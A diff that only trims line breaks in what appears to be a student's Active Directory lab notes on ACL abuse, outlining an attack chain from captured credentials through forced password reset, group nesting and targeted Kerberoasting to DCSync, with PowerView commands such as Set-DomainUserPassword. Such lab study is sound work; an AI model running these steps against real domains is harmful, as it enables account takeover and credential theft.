@@ -14,11 +14,11 @@ notes
 
 Attack chain: `wley` (creds from Responder + hashcat) → ForceChangePassword `damundsen` → GenericWrite `Help Desk Level 1` → nested into `Information Technology` → GenericAll `adunn` → DCSync.
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### Force Change damundsen's Password (as wley)
 
@@ -47,11 +47,11 @@ Force-reset:
 + PS> Set-DomainUserPassword -Identity damundsen -AccountPassword $damundsenPassword -Credential $Cred -Verbose
 ```
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### Add damundsen to Help Desk Level 1 (GenericWrite)
 
@@ -73,11 +73,11 @@ Verify:
 + PS> Get-DomainGroupMember -Identity "Help Desk Level 1" | Select MemberName
 ```
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### Targeted Kerberoast adunn (GenericAll → set fake SPN)
 
@@ -109,11 +109,11 @@ Crack the TGS:
 
 Always remove the fake SPN when done — clean up after yourself.
 
-<br><br>
+<br>
 
 ---
 
-<br><br>
+<br>
 
 ### ACL Abuse Tactics Exercise
 
